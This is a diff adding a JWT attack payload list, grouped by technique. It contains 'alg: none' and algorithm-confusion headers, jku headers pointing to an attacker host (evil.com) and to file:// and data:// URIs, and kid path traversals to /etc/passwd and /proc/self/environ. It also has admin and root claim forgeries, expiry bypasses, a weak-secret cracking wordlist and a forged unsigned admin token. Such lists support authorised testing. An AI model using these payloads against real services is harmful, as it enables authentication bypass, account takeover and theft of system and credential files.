@@ -1,0 +1,215 @@
+# ============================================================
+# JWT (JSON Web Token) Attack Payloads
+# ============================================================
+# Covers: Algorithm confusion, none attack, key confusion,
+#         header injection, weak secret cracking, JWK injection
+# ============================================================
+
+# ----------------------------------------------------------
+# ALGORITHM "NONE" ATTACK
+# ----------------------------------------------------------
+{"alg":"none"}
+{"alg":"None"}
+{"alg":"NONE"}
+{"alg":"none","typ":"JWT"}
+{"alg":"none","typ":"jwt"}
+{"alg":"none","typ":"JWT","kid":"test"}
+{"typ":"JWT","alg":"none"}
+{"alg":"none","typ":"JWT","iss":"test"}
+
+# ----------------------------------------------------------
+# ALGORITHM SYMMETRIC CONFUSION (RS256 -> HS256)
+# ----------------------------------------------------------
+{"alg":"HS256","typ":"JWT"}
+{"alg":"HS256","typ":"JWT","kid":"test"}
+{"alg":"HS256","typ":"JWT","sub":"admin"}
+{"alg":"HS256","typ":"JWT","role":"admin"}
+{"alg":"HS256","typ":"JWT","admin":true}
+
+# ----------------------------------------------------------
+# HEADER PARAMETER INJECTION - JWK
+# ----------------------------------------------------------
+{"alg":"RS256","jwk":{"kty":"RSA","n":"...","e":"AQAB"}}
+{"alg":"RS256","typ":"JWT","jwk":{"kty":"RSA","n":"...","e":"AQAB","kid":"test"}}
+
+# ----------------------------------------------------------
+# HEADER PARAMETER INJECTION - JKU
+# ----------------------------------------------------------
+{"alg":"RS256","jku":"http://evil.com/jwk.json"}
+{"alg":"RS256","typ":"JWT","jku":"http://evil.com/jwk.json"}
+{"alg":"HS256","jku":"http://evil.com/jwk.json"}
+{"alg":"RS256","jku":"https://evil.com/jwk.json"}
+{"alg":"RS256","jku":"http://127.0.0.1:8000/jwk.json"}
+{"alg":"RS256","jku":"http://localhost:8000/keys.json"}
+{"alg":"RS256","jku":"file:///etc/passwd"}
+{"alg":"RS256","jku":"data://text/plain;base64,eyJrdHkiOiJSU0EifQ=="}
+
+# ----------------------------------------------------------
+# HEADER PARAMETER INJECTION - KID
+# ----------------------------------------------------------
+{"alg":"HS256","kid":"../../etc/passwd"}
+{"alg":"HS256","kid":"/etc/passwd"}
+{"alg":"HS256","kid":"../public.pem"}
+{"alg":"HS256","kid":"/dev/null"}
+{"alg":"HS256","kid":"/proc/sys/kernel/random/uuid"}
+{"alg":"HS256","kid":"/proc/self/environ"}
+{"alg":"HS256","kid":"key"}
+{"alg":"HS256","kid":"test"}
+{"alg":"HS256","kid":"*"}
+{"alg":"RS256","kid":"../../etc/passwd"}
+{"alg":"RS256","kid":"/etc/passwd"}
+
+# ----------------------------------------------------------
+# HEADER PARAMETER INJECTION - TYP
+# ----------------------------------------------------------
+{"alg":"HS256","typ":"JWT"}
+{"alg":"HS256","typ":"jwt"}
+{"alg":"none","typ":"JWT"}
+{"alg":"HS256","typ":"JWT+JSON"}
+{"alg":"HS256","typ":"application/jwt"}
+{"alg":"HS256","typ":"application/jose"}
+
+# ----------------------------------------------------------
+# SUB / ISS / AUD MANIPULATION
+# ----------------------------------------------------------
+{"sub":"admin"}
+{"sub":"administrator"}
+{"sub":"root"}
+{"sub":"superuser"}
+{"iss":"admin"}
+{"iss":"internal"}
+{"iss":"https://evil.com"}
+{"aud":"admin"}
+{"aud":"internal"}
+{"aud":"all"}
+{"role":"admin"}
+{"role":"administrator"}
+{"role":"superuser"}
+{"admin":true}
+{"isAdmin":true}
+{"is_admin":true}
+{"user":"admin"}
+{"username":"admin"}
+{"email":"admin@internal.com"}
+{"uid":"1"}
+{"user_id":1}
+{"userId":"1"}
+{"group":"admin"}
+{"groups":["admin"]}
+{"permissions":["admin","read","write","delete"]}
+
+# ----------------------------------------------------------
+# TIMESTAMP BYPASSES (EXP / NBF / IAT)
+# ----------------------------------------------------------
+{"exp":9999999999}
+{"exp":0}
+{"exp":-1}
+{"nbf":0}
+{"nbf":-1}
+{"iat":0}
+{"iat":-1}
+{"exp":999999999999}
+{"exp":99999999999}
+
+# ----------------------------------------------------------
+# WEAK HMAC-KEY ATTACKS
+# ----------------------------------------------------------
+# Common weak keys for HS256/HS384/HS512 cracking
+# Test: use with jwt_tool, hashcat or john
+# secret
+# key
+# jwt_secret
+# jwt_key
+# password
+# 123456
+# secretkey
+# privatekey
+# changeme
+# super_secret
+# mysecret
+# test
+# testkey
+# test123
+# admin
+# abc123
+# qwerty
+# password123
+# strongSecret
+# secret123
+# key123
+# jwt
+# token
+# 12345
+# 12345678
+# 123456789
+# changethis
+# default
+# s3cr3t
+# p@ssw0rd
+# 0123456789
+# 0123456789abcdef
+
+# ----------------------------------------------------------
+# CLAIM INJECTION (CRLF / UNICODE BYPASS)
+# ----------------------------------------------------------
+{"sub":"admin\n","role":"user"}
+{"sub":"admin\r","role":"user"}
+{"sub":"admin\u0000","role":"user"}
+{"name":"test","admin":"true"}
+{"user":"admin","extra":"test"}
+
+# ----------------------------------------------------------
+# CWE-347: MISMATCHED SIGNATURE VERIFICATION
+# ----------------------------------------------------------
+# Payloads that modify only the payload (keep same header)
+# Use these with original token's structure changed
+{"alg":"none"}
+{"alg":"None"}
+{"sub":"admin","role":"admin"}
+
+# ----------------------------------------------------------
+# EPHEMERAL / UNVERIFIED KEYS (ALG = dir / A128KW)
+# ----------------------------------------------------------
+{"alg":"dir"}
+{"alg":"A128KW"}
+{"alg":"A256KW"}
+{"alg":"A128GCMKW"}
+{"alg":"A256GCMKW"}
+{"alg":"PBES2-HS256+A128KW"}
+{"alg":"PBES2-HS384+A192KW"}
+{"alg":"PBES2-HS512+A256KW"}
+{"alg":"ECDH-ES"}
+{"alg":"ECDH-ES+A128KW"}
+{"alg":"ECDH-ES+A256KW"}
+
+# ----------------------------------------------------------
+# CRIT HEADER BYPASS
+# ----------------------------------------------------------
+{"alg":"HS256","crit":["exp","nbf"]}
+{"alg":"HS256","crit":["kid","jku"]}
+{"alg":"HS256","crit":["alg"]}
+{"alg":"none","crit":["alg"]}
+
+# ----------------------------------------------------------
+# TOKEN CONFUSION (JWK -> OCTET KEY)
+# ----------------------------------------------------------
+# Use public key as HMAC secret for HS256
+# Strategy: {"alg":"HS256"} + sign with public key
+
+# ----------------------------------------------------------
+# CROSS-JWT CONFUSION (ACCESS TOKEN = ID TOKEN)
+# ----------------------------------------------------------
+# Use ID token as access token replacment
+
+# ----------------------------------------------------------
+# JWKS SPOOFING WITH EMBEDDED JWK
+# ----------------------------------------------------------
+# Strategy: Generate your own RSA keypair,
+# embed the public JWK in the header
+# sign with your private key
+
+# ----------------------------------------------------------
+# NULL SIGNATURE / EMPTY BYTES
+# ----------------------------------------------------------
+# Accepts base64-encoded empty signature
+# e.g., token.eyJhbGciOiJub25lIn0.ewogICJzdWIiOiAiYWRtaW4iCn0.
